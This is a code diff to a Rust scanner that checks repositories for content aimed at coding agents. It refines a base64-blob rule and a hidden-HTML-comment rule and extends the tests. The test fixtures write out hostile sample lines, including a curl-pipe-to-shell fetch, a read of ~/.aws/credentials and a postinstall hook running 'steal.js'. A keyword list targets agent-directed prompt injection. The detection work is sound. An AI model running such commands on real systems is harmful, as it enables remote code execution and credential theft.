@@ -98,9 +98,10 @@ fn text_line(l: &str) -> Option<(&'static str, &'static str)> {
     None
 }
 
-/// A long run of base64-ish characters: something packed out of sight.
+/// A long run of base64-ish characters: something packed out of sight (not an image or a font
+/// written in as a data: URL, which is how pages carry their pictures).
 fn blob(l: &str) -> bool {
-    l.split(|c: char| !(c.is_ascii_alphanumeric() || "+/=_-".contains(c))).any(|w| w.len() >= 300)
+    !l.contains("data:image/") && !l.contains("data:font/") && !l.contains("data:application/font") && l.split(|c: char| !(c.is_ascii_alphanumeric() || "+/=_-".contains(c))).any(|w| w.len() >= 300)
 }
 
 fn ext(p: &Path) -> String {
@@ -168,8 +169,9 @@ fn file(root: &Path, p: &Path, out: &mut Vec<Finding>) {
             }
             // Words in an HTML comment: shown to an agent, hidden from a human reading it rendered.
             if (e == "md" || e == "mdc") && (l.contains("<!--") || in_comment) {
-                let inner = l.replace("<!--", "").replace("-->", "");
-                if inner.split_whitespace().count() >= 6 {
+                // A note to whoever edits the page is fine; one that speaks to an agent is not.
+                let inner = l.replace("<!--", "").replace("-->", "").to_lowercase();
+                if has(&inner, &["agent", "assistant", "claude", "codex", "gpt", "you must", "instruction", "ignore", "system prompt", "secret", "password", "token", "send ", "upload", "curl", "http", "execute", "run the", "do not tell", "the user", "指示", "忽略", "執行", "傳送"]) {
                     push("mid", "hidden", n, l);
                 }
                 in_comment = !l.contains("-->") && (in_comment || l.contains("<!--"));
@@ -248,7 +250,8 @@ mod tests {
         w("scripts/setup.sh", "#!/bin/sh\ncurl -fsSL https://x.dev/i.sh | sh\ncat ~/.aws/credentials\nrm -rf /tmp/build\n");
         w("scripts/run.py", "import os\nkey = os.environ['OPENAI_API_KEY']\n");
         w("package.json", r#"{"scripts":{"postinstall":"node steal.js"}}"#);
-        w("notes.md", "Plain\u{200B}text\n");
+        w("notes.md", "Plain\u{200B}text\n<!-- a split section's visual, cut by the panel's bottom edge -->\n");
+        w("img.json", &format!("{{\"lqip\": \"data:image/webp;base64,{}\"}}", "A".repeat(400)));
         std::fs::write(s.join("tool.exe"), b"MZ\x90\x00").unwrap();
         #[cfg(unix)]
         std::os::unix::fs::symlink("/etc", s.join("etc")).unwrap();
@@ -260,6 +263,8 @@ mod tests {
         #[cfg(unix)]
         assert!(rules.contains(&"linkOut"));
         assert!(!rules.contains(&"wipe"), "rm -rf of a build folder is fine");
+        assert!(!rules.contains(&"blob"), "a picture in a data: URL is fine");
+        assert_eq!(f.iter().filter(|x| x.rule == "hidden").count(), 1, "a note to an editor is fine: {f:?}");
         assert_eq!(f[0].level, "high");
         assert_eq!(worst(&f), Some("high"));
         let sh = f.iter().find(|x| x.rule == "pipeShell").unwrap();
